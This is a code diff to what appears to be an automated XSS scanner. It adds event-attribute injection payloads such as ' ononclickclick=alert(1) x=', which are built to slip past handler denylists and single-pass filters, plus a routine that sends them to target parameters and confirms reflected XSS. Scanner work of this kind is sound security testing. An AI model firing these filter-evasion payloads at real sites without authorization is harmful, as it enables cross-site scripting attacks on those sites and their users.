@@ -118,6 +118,17 @@ _UNTERMINATED_TAG_PAYLOADS = (
     "<svg onload=alert(1) ",
 )
 
+# Phase 266: bare event-attribute injections for endpoints that strip angle
+# brackets and remove only a list of common handler names from inside an open
+# tag (<div REFLECTION>).  ``ondblclick``/``onpointerover`` survive the common
+# denylists; ``ononclickclick`` defeats a single-pass filter that removes
+# ``onclick`` once, rejoining into a live ``onclick`` attribute.
+_EVENT_ATTR_FALLBACKS = (
+    (" ondblclick=alert(1) x=", None),
+    (" onpointerover=alert(1) x=", None),
+    (" ononclickclick=alert(1) x=", " onclick=alert(1) x="),
+)
+
 
 def _fullwidth_markup(s: str) -> str:
     """Map ASCII punctuation to fullwidth forms, keeping alphanumerics/``_``.
@@ -1109,6 +1120,21 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 and context == "html_element"):
             confirmed = self._try_unterminated_tag(
                 req, url, method, params, data, param, is_body, context)
+        # Phase 266: marker reflected inside an open tag after angle brackets
+        # were stripped (<div REFLECTION>); try event attributes that survive
+        # common handler denylists, including a single-pass denylist rejoin.
+        if (not confirmed and not csp_strict
+                and context == "html_element"):
+            _ev_text = resp.text or ""
+            _ev_idx = _ev_text.find(reflected_marker or marker)
+            _ev_in_tag = (
+                _ev_idx >= 0
+                and _ev_text.rfind("<", 0, _ev_idx)
+                > _ev_text.rfind(">", 0, _ev_idx)
+            )
+            if _ev_in_tag:
+                confirmed = self._try_event_attr_fallbacks(
+                    req, url, method, params, data, param, is_body, context)
         # Phase 33: parameter position shifting (Burp-style).  WAFs often
         # guard only the parameter's ORIGINAL location (query or body).
         # When a WAF is present and nothing confirmed, re-fire the top
@@ -1660,6 +1686,70 @@ class Scanner(StoredBlindMixin, AdvancedLayerMixin, CrawlMixin):
                 continue
             self._record(req, url, method, param, is_body, "reflected",
                          context, variant, [chain_name], v, resp, token)
+            return True
+        return False
+
+    def _try_event_attr_fallbacks(self, req, url, method, params, data, param,
+                                  is_body, context):
+        """Phase 266: bounded bare event-attribute injection fallback.
+
+        For a reflection sitting inside an open tag (for example
+        ``<div REFLECTION>`` after the server strips ``<``/``>``), try a
+        short fixed set of event attributes.  One template is a single-pass
+        denylist rejoin: ``ononclickclick`` becomes ``onclick`` after one
+        ``onclick`` substring is removed; in that case the survival gate
+        accepts the exact rejoined attribute that actually appeared in the
+        response instead of the pre-filter input.
+        """
+        self.coverage.touch_layer(
+            url, "L1_reflected", method,
+            detail=f"param='{param}' bare event-attribute fallback")
+        for template, expected_template in _EVENT_ATTR_FALLBACKS:
+            self._check_cancel()
+            token = "xssv_" + secrets.token_hex(4)
+            marked = verifier.mark(template, token)
+            expected = (verifier.mark(expected_template, token)
+                        if expected_template else marked)
+            if token not in marked or token not in expected:
+                continue
+            self.coverage.record_param(url, param, in_body=is_body,
+                                       method=method,
+                                       payload_class=context,
+                                       payloads_sent=1)
+            probe = self._set_param(params, data, param, marked, is_body)
+            send_params, send_data = self._skip_filtered(
+                probe["params"], probe["data"])
+            try:
+                resp = req.request(method, url, params=send_params,
+                                   data=send_data)
+                self._bump()
+                self.coverage.record_request(url, method)
+            except Exception:
+                continue
+            w = wafmod.detect(resp)
+            if w["waf"]:
+                with self._lock:
+                    if not self.waf_name:
+                        self.waf_name = w["waf"]
+            if w["blocked"] and w["reason"]:
+                continue
+            resp_text = resp.text or ""
+            if token not in resp_text:
+                continue
+            v = verifier.verify_semantic(
+                resp_text, token, response_headers=dict(resp.headers))
+            if not v["confirmed"]:
+                continue
+            survived = verifier.payload_survived(resp_text, marked)
+            transforms = []
+            if (not survived and expected != marked
+                    and verifier.payload_survived(resp_text, expected)):
+                survived = True
+                transforms = ["denylist_rejoin"]
+            if not survived:
+                continue
+            self._record(req, url, method, param, is_body, "reflected",
+                         context, marked, transforms, v, resp, token)
             return True
         return False
 
